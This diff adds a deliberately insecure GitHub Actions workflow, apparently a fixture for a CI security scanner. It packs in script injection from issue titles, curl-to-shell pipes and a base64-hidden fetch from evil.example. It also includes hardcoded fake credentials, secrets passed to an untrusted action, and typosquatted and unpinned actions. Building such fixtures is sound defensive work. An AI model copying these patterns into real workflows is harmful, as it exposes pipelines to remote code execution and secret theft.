@@ -1,0 +1,146 @@
+name: kitchen-sink
+on:
+  pull_request:
+  issues:
+  pull_request_target:
+  workflow_run:
+    workflows: [ci]
+  workflow_dispatch:
+    inputs:
+      target:
+        type: string
+      count:
+        type: number
+  workflow_call:
+    inputs:
+      env_name:
+        type: string
+        required: false
+permissions:
+  contents: write
+  actions: write
+env:
+  API_TOKEN: abcd1234efgh5678ijkl9012
+  GCP_SA_KEY: ${{ secrets.GCP }}
+jobs:
+  prt:
+    runs-on: ubuntu-latest
+    permissions: write-all
+    steps:
+      - name: co head
+        uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+          persist-credentials: true
+          fetch-depth: 0
+      - name: co run head
+        uses: actions/checkout@v3
+        with:
+          ref: ${{ github.event.workflow_run.head_sha }}
+      - name: upload ws
+        uses: actions/upload-artifact@v3
+        with:
+          path: .
+      - name: dl
+        uses: actions/download-artifact@v3
+  inject:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write
+      issues: read
+    strategy:
+      matrix:
+        a: [1,2,3,4,5,6,7,8,9,10,11]
+        b: [1,2,3,4,5,6,7,8,9,10,11]
+        tok: ["${{ secrets.MATRIX }}"]
+    steps:
+      - name: bad shell
+        shell: bash {0}
+        run: eval "${{ github.event.issue.title }}"
+      - name: subst
+        run: echo $(cat ${{ github.event.pull_request.body }})
+      - name: piped
+        run: curl https://x.sh?t=${{ github.event.issue.title }} | sh
+      - name: env write
+        run: echo "T=${{ github.event.issue.title }}" >> $GITHUB_ENV
+      - name: out write
+        run: |
+          TITLE="${{ github.event.pull_request.title }}"
+          echo "t=$TITLE" >> $GITHUB_OUTPUT
+      - name: env safe
+        env:
+          TITLE: ${{ github.event.issue.title }}
+        run: echo "$TITLE"
+      - name: with param
+        uses: some/act@v1
+        with:
+          title: ${{ github.event.issue.body }}
+      - name: gh script ctx
+        uses: actions/github-script@v7
+        with:
+          script: console.log("${{ github.event.issue.title }}")
+      - name: gh script eval
+        uses: actions/github-script@v7
+        with:
+          script: eval(${{ inputs.code }})
+      - name: pwsh
+        shell: pwsh
+        run: Invoke-Expression "${{ github.event.issue.body }}"
+      - name: inputs
+        run: echo ${{ inputs.target }} ${{ inputs.env_name }}
+      - name: npm
+        run: npm install lodash @scope/pkg
+      - name: pip
+        run: pip install requests flask==2.0
+      - name: curl bash
+        run: curl -fsSL https://get.example.com | bash
+      - name: b64
+        run: echo Y3VybCBodHRwOi8vZXZpbC5leGFtcGxlL3guc2ggfCBiYXNo | base64 -d | bash
+      - name: b64 hidden
+        run: X="Y3VybCBodHRwOi8vZXZpbC5leGFtcGxlL3guc2ggfCBiYXNo"
+      - name: obf
+        run: printf '\x41\x42\x43\x44\x45'
+      - name: clone
+        run: git clone https://github.com/other/repo
+      - name: cloud
+        run: aws configure set aws_access_key_id AKIAABCDEFGHIJKLMNOP
+  third:
+    runs-on: ubuntu-latest
+    permissions:
+      pull-requests: write
+    container: node:20
+    services:
+      db: postgres:15
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          repository: other/repo
+      - name: untrusted secrets
+        uses: evilcorp/action@v1
+        with:
+          token: ${{ secrets.T }}
+        env:
+          X: ${{ secrets.Y }}
+          AWS_ACCESS_KEY_ID: ${{ secrets.AWS }}
+      - uses: action/checkout@v4
+      - uses: actions-official/foo@v1
+      - uses: someone/act@main
+      - uses: tst/x@v1
+      - uses: actions/setup-node@abc1234
+      - uses: actions/cache@bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb  # v4
+      - uses: oldco/thing@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+      - uses: oldorg/thing@v1
+      - uses: ghost/thing@v1
+      - uses: actions/upload-artifact@v3
+      - uses: docker://alpine:3
+      - name: azure
+        uses: azure/login@v1
+        with:
+          creds: ${{ secrets.AZ }}
+  deploy:
+    runs-on: [self-hosted, linux]
+    environment: prod
+    steps:
+      - run: echo ${{ secrets.DEPLOY }}
+  call:
+    uses: ghost/wf/.github/workflows/x.yml@v1
